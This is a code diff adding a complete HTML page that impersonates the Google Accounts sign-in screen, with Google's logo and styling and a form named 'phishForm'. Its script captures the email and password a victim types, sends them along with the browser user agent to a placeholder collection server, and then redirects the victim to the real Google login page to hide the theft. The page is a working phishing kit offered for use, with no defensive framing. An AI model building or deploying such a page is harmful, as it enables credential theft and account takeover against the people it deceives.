@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <style>
+        body {
+            font-family: Roboto, Arial, sans-serif;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            background: #fff;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            width: 400px;
+            padding: 40px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        .logo img {
+            height: 48px;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            margin: 0 0 24px 0;
+            text-align: center;
+        }
+        .input-group {
+            margin-bottom: 16px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        input:focus {
+            outline: none;
+            border-color: #1a73e8;
+        }
+        .btn-primary {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            padding: 12px;
+            width: 100%;
+            border-radius: 4px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 8px;
+        }
+        .btn-primary:hover {
+            background-color: #1557b0;
+        }
+        .link {
+            display: block;
+            text-align: center;
+            margin-top: 16px;
+            color: #1a73e8;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+            <!-- Use a placeholder or actual Google logo image -->
+            <img src="https://www.gstatic.com/images/branding/googlemybusiness/2x/GoogleMyBusinessLogo-244x60.png" alt="Google">
+        </div>
+        <h1>Sign in</h1>
+        <form id="phishForm">
+            <div class="input-group">
+                <input type="text" id="email" placeholder="Email or phone" required>
+            </div>
+            <div class="input-group">
+                <input type="password" id="password" placeholder="Password" required>
+            </div>
+            <button type="submit" class="btn-primary">Next</button>
+        </form>
+        <a href="#" class="link">Forgot password?</a>
+    </div>
+
+    <script>
+        document.getElementById('phishForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            // Send data to your backend
+            fetch('https://your-backend-url.com/collect', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    email: email,
+                    password: password,
+                    user_agent: navigator.userAgent,
+                    timestamp: new Date().toISOString()
+                })
+            }).then(response => {
+                if (response.ok) {
+                    // Redirect to a fake "signed in" page or the real Google
+                    window.location.href = 'https://accounts.google.com/ServiceLogin?hl=en';
+                } else {
+                    console.error('Failed to send credentials');
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+            });
+        });
+    </script>
+</body>
+</html>
